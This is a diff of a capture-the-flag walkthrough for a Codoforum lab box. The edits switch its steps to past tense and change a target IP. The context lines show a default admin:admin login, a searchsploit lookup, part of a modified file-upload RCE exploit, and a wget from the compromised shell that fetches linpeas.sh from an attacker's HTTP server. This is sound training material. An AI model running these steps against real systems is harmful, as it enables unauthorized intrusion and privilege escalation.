@@ -2,10 +2,10 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
-sudo autorecon 192.168.149.148
+sudo autorecon 192.168.112.23
 ```
 
 Open ports discovered:
@@ -40,9 +40,9 @@ The current version of some software is 5.2.
 
 Explore the homepage at `http://192.168.112.23/`. The site is powered by Codoforum and contains a post stating: `The only user available to login in the front-end is admin with the password that you set during the installation.` This indicates the login username is `admin`.
 
-Navigate to `http://192.168.112.23/admin/` and log in with the default credentials `admin:admin`. The admin dashboard at `http://192.168.112.23/admin/index.php` confirms the installed version is **V.5.1.105**.
+Navigated to `http://192.168.112.23/admin/` and log in with the default credentials `admin:admin`. The admin dashboard at `http://192.168.112.23/admin/index.php` confirms the installed version is **V.5.1.105**.
 
-Search for known vulnerabilities against Codoforum:
+Searched for known vulnerabilities against Codoforum:
 
 ```
 searchsploit codoforum
@@ -80,7 +80,7 @@ diff 50978.py 50978_modified.py
 >     payloadExec = session.get(payloadURL + randomFileName + '.php')
 ```
 
-Run the modified exploit script:
+Ran the modified exploit script:
 
 ```
 CODOFORUM V5.1 ARBITRARY FILE UPLOAD TO RCE(Authenticated)
@@ -110,7 +110,7 @@ There is no `local.txt` flag on this machine.
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 # Host
@@ -127,7 +127,7 @@ www-data@codo:/tmp$ which wget
 www-data@codo:/tmp$ wget http://192.168.45.189:9001/linux/enum/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 www-data@codo:/tmp$ chmod +x linpeas.sh
